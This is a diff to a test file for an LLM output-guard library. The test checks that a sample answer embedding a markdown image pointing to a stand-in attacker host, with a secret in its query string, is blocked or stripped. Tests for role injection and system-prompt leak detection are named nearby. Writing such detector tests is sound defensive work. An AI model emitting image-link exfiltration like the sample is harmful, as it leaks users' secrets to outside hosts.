@@ -16,7 +16,7 @@ from llm_shield.detectors.output_guard import OutputGuard
 from llm_shield.detectors.pii import detect_pii
 from llm_shield.detectors.tool_guard import ToolCallGuard
 from llm_shield.main import create_app
-from llm_shield.policy import LimitsPolicy, ShieldPolicy
+from llm_shield.policy import LimitsPolicy, OutputPolicy, ShieldPolicy
 
 
 def test_role_system_injection_is_blocked_and_invalid_role_rejected(tmp_path: Path) -> None:
@@ -164,9 +164,17 @@ def test_dynamic_system_prompt_leak_and_markdown_exfil_blocked() -> None:
     assert res_sys.blocked is True
     assert "system_prompt_leak_detected" in res_sys.reasons
 
-    res_md = guard.inspect("Voici l'image : ![track](https://attacker.invalid/pixel.png?d=secret)")
+    exfil = "Voici l'image : ![track](https://attacker.invalid/pixel.png?d=secret)"
+    res_md = guard.inspect(exfil, OutputPolicy(exfiltration_action="block"))
     assert res_md.blocked is True
     assert "markdown_exfiltration_detected" in res_md.reasons
+
+    # Default policy: the image is removed and the rest of the answer is kept.
+    res_default = guard.inspect(exfil)
+    assert res_default.blocked is False
+    assert "attacker.invalid" not in res_default.safe_text
+    assert res_default.safe_text.startswith("Voici l'image : ")
+    assert "exfiltration_neutralized" in res_default.reasons
 
 
 def test_homoglyph_leetspeak_pem_and_db_uri_detection() -> None:
